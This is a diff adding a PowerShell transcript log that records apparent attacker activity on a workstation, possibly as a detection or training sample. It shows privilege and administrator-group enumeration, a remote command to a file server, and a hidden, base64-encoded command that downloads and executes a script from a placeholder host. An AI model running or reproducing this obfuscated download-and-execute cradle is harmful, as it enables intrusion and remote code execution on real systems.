@@ -1,0 +1,46 @@
+**********************
+Windows PowerShell transcript start
+Start time: 20261120105202
+Username: CORP\alice
+RunAs User: CORP\alice
+Configuration Name: 
+Machine: WS-ALICE (Microsoft Windows NT 10.0.26100.0)
+Host Application: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+Process ID: 6120
+PSVersion: 5.1.26100.2161
+PSEdition: Desktop
+**********************
+Transcript started, output file is C:\Users\alice\Documents\PowerShell_transcript.WS-ALICE.Qx7kP2aV.20261120105202.txt
+**********************
+Command start time: 20261120105205
+**********************
+PS C:\Users\alice> whoami /priv
+
+PRIVILEGES INFORMATION
+----------------------
+SeShutdownPrivilege           Shut down the system         Disabled
+**********************
+Command start time: 20261120105240
+**********************
+PS C:\Users\alice> Get-LocalGroupMember Administrators
+
+ObjectClass Name                 PrincipalSource
+User        WS-ALICE\Administrator Local
+User        WS-ALICE\support       Local
+**********************
+Command start time: 20261120105301
+**********************
+PS C:\Users\alice> Invoke-Command -ComputerName SRV-FILE01 -ScriptBlock { hostname }
+SRV-FILE01
+**********************
+Command start time: 20261120105404
+**********************
+PS C:\Users\alice> powershell -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwB0AG8AbwBsAHMALgBlAHgAYQBtAHAAbABlAC4AYwBvAG0ALwB1AC4AcABzADEAJwApAA==
+**********************
+Command start time: 20261120105520
+**********************
+PS C:\Users\alice> Stop-Transcript
+**********************
+Windows PowerShell transcript end
+End time: 20261120105520
+**********************
